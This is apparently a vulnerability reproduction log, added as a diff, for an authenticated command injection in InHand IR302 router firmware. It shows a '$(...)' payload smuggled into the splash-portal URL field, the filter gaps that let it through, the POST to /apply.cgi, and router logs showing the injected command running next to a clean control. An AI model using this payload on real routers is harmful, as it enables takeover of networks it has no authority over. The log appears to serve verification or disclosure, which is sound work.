@@ -1,0 +1,49 @@
+CVE-2026-142340  InHand IR302 < 3.5.120  HTTP -> command execution
+==========================================================================
+payload : $(touch /www/cve_proof.txt)http://splash.example/
+          49 bytes; setup-portal.jsp:81 accepts 1..1024 and looks
+          for no shell metacharacters.  ($, ( and ) pass the
+          server-side check; > | ` " ' do not.)
+[1] login                 : web_session=6916e1e2
+[2] POST /apply.cgi       : HTTP 200
+[3] permission gate       : passed
+[4] firmware stored value : yes
+[5] service action queued : portal-restart
+[6] portal start ran      : yes
+[7] injected cmd executed : yes
+    | Dec 11 06:05:26 InRouter daemon.info httpd[1245]: nvram set portal_splash_url=$(touch /www/cve_proof.txt)http://splash.example/
+    | SERVICEGUARD: _action_service=[portal-restart]
+    | SERVICEGUARD: wrote /etc/chilli/config:
+    | SERVICEGUARD| HS_UAMFORMAT=$(touch /www/cve_proof.txt)http://splash.example/
+    | SERVICEGUARD| HS_UAMHOMEPAGE=
+    | SERVICEGUARD| HS_UAMALLOW=
+    | SERVICEGUARD: running /etc/chilli/chilli start
+    | SERVICEGUARD| -n $Starting chilli:
+    | SERVICEGUARD| Cannot find device "eth1"
+    | SERVICEGUARD| /etc/chilli/chilli: line 66: daemon: not found
+    | SERVICEGUARD|
+    | SERVICEGUARD: EXECUTED -> /www/cve_proof.txt exists, 0 bytes
+    | SERVICEGUARD: not seen -> /tmp/CVE_2026_142340_PROOF absent
+[8] benign control        : clean (marker absent)
+    | SERVICEGUARD: _action_service=[portal-restart]
+    | SERVICEGUARD: wrote /etc/chilli/config:
+    | SERVICEGUARD| HS_UAMFORMAT=http://splash.example/
+    | SERVICEGUARD| HS_UAMHOMEPAGE=
+    | SERVICEGUARD| HS_UAMALLOW=
+    | SERVICEGUARD: running /etc/chilli/chilli start
+    | SERVICEGUARD| -n $Starting chilli:
+    | SERVICEGUARD| Cannot find device "eth1"
+    | SERVICEGUARD| /etc/chilli/chilli: line 66: daemon: not found
+    | SERVICEGUARD|
+    | SERVICEGUARD: not seen -> /www/cve_proof.txt absent
+    | SERVICEGUARD: not seen -> /tmp/CVE_2026_142340_PROOF absent
+
+    login              yes
+    permission_passed  yes
+    stored             yes
+    service_action     yes
+    guard_ran          yes
+    executed           yes
+    control_clean      yes
+
+REPRO_VERDICT: PASS  an authenticated HTTP request wrote a $() payload into nvram, the firmware turned it into HS_UAMFORMAT=<payload> in /etc/chilli/config, chilli sourced that file and the injected command ran; the benign control did not.
